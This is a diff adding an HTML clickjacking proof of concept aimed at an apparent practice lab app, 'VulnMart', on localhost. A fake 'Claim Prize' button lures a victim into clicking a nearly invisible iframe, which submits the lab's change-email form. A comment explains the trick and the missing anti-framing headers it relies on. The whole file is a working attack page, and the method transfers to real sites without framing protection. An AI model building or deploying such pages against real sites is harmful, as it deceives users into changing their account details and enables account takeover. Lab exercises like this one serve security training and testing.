@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<title>Win a Prize!</title>
+<style>
+  iframe { position:absolute; top:0; left:0; width:700px; height:500px; opacity:0.001; z-index:2; }
+  .decoy { position:absolute; top:230px; left:280px; z-index:1; padding:14px 28px;
+           background:gold; font-weight:bold; font-size:18px; cursor:pointer; }
+</style>
+</head>
+<body>
+<h1>Click the button to claim your free prize!</h1>
+<div class="decoy">🎁 CLAIM PRIZE 🎁</div>
+
+<!--
+  Clickjacking PoC. The real VulnMart page is loaded invisibly on top of
+  the decoy button. The victim thinks they're clicking "Claim Prize" but
+  they're actually clicking the real "Update" button on change-email.php
+  underneath. This works because VulnMart sends no X-Frame-Options or
+  Content-Security-Policy: frame-ancestors header.
+  Update the src URL to match your local path/port.
+-->
+<iframe src="http://localhost/VulnMart-PracticeLab/change-email.php"></iframe>
+</body>
+</html>
